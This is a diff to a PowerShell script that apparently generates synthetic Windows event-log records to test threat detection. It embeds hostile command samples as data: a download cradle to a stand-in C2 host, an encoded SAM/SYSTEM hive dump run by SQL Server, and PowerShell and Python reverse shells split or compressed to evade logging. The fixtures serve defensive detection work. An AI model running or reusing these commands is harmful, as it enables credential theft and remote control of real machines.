@@ -140,6 +140,15 @@ $ev += Ev $tIn.AddMinutes(2).AddSeconds(1) 4104 'Microsoft-Windows-PowerShell/Op
 $cradle = 'IEX (New-Object Net.WebClient).Download' + "String('http://evil-c2.example/s.ps1')"
 $enc2 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cradle))
 $ev += Ev $tIn.AddMinutes(3) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; CommandLine = "powershell.exe -nop -ep bypass -EncodedCommand $enc2"; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
+# SQL Server starting an encoded PowerShell that dumps the SAM hive (Sysmon 1): script type Credential theft
+$sam = 'reg save hklm\sam C:\Windows\Temp\s.hiv; reg save hklm\system C:\Windows\Temp\y.hiv'
+$enc3 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($sam))
+$ev += Ev $tIn.AddMinutes(3).AddSeconds(10) 1 $SysmonChan $SysmonProv $ws ([ordered]@{ User = 'CORP\svc_sql'; Image = 'C:\Windows\System32\cmd.exe'; CommandLine = "`"C:\WINDOWS\system32\cmd.exe`" /c powershell -nop -w hidden -enc $enc3"; ParentImage = 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe' })
+# A script block PowerShell logged in two parts (4104 MessageTotal 2): joined, it is a reverse shell
+$rs1 = '$c = New-Object Net.Sockets.TCPClient(''10.10.66.6'',4447);'
+$rs2 = '$s = $c.GetStream(); [byte[]]$b = 0..65535|%{0}; while(($i = $s.Read($b, 0, $b.Length)) -ne 0){ $d = (New-Object Text.ASCIIEncoding).GetString($b,0,$i) }'
+$ev += Ev $tIn.AddMinutes(3).AddSeconds(20) 4104 'Microsoft-Windows-PowerShell/Operational' 'Microsoft-Windows-PowerShell' $ws ([ordered]@{ MessageNumber = '1'; MessageTotal = '2'; ScriptBlockText = $rs1; ScriptBlockId = 'c0ffee01'; Path = 'C:\Users\Public\zzsys.ps1' })
+$ev += Ev $tIn.AddMinutes(3).AddSeconds(20) 4104 'Microsoft-Windows-PowerShell/Operational' 'Microsoft-Windows-PowerShell' $ws ([ordered]@{ MessageNumber = '2'; MessageTotal = '2'; ScriptBlockText = $rs2; ScriptBlockId = 'c0ffee01'; Path = 'C:\Users\Public\zzsys.ps1' })
 $pyCode = 'import socket,os;s=socket.socket();s.connect(("203.0.113.45",4446));' + 'os.dup2(s.fileno(),0);os.system("whoami")'
 $zms = New-Object IO.MemoryStream
 $zs = New-Object IO.Compression.ZLibStream($zms, [IO.Compression.CompressionMode]::Compress)
